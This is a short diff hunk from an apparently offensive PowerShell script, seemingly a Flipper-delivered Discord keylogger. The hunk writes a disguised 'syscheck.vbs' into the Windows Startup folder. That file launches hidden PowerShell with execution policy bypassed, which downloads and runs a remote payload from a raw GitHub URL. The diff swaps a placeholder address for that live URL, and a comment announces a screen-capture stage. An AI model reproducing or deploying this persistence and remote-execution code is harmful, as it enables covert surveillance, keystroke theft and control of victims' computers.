@@ -68,7 +68,7 @@ Start-Job -ScriptBlock {
 $wscriptPath = "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\syscheck.vbs"  
 @"  
 Set objShell = CreateObject("WScript.Shell")  
-objShell.Run "powershell -Exec Bypass -Window Hidden -C `"IEX (New-Object Net.WebClient).DownloadString('http://YOUR_RAW_PS1_URL/payload.ps1')`"", 0  
+objShell.Run "powershell -Exec Bypass -Window Hidden -C `"IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/alirola/flipper_discord_keylogger/refs/heads/main/payload.ps1')`"", 0  
 "@ | Out-File $wscriptPath -Encoding ASCII  
 
 # Stage 5: Lightweight Screen Capture (JPEG2000 + Chunking)  
